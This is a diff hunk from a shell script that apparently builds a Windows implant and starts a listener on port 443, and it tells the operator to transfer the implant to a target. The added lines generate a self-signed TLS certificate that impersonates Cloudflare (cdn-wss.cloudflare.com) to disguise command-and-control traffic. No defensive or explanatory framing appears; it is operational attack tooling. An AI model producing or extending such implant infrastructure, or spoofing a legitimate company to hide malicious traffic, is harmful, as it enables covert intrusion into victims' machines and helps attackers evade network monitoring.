@@ -47,6 +47,14 @@ echo "[+] Binary ready: $IMPLANT_PATH"
 echo "[+] Size: $(du -h ./ers-w.exe | cut -f1)"
 echo "[+] ============================================"
 echo ""
+if [ ! -f cert.pem ] || [ ! -f key.pem ]; then
+    echo "[*] Generating TLS certificates..."
+    openssl req -x509 -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 \
+      -keyout key.pem -out cert.pem -days 730 -nodes \
+      -subj '/C=US/ST=California/O=Cloudflare Inc/CN=cdn-wss.cloudflare.com' 2>/dev/null
+    echo "[+] TLS certificates generated"
+fi
+
 echo "[*] Starting listener on port ${PORT:-443} ..."
 echo "[*] Transfer implant to Windows target: $IMPLANT_PATH"
 echo ""
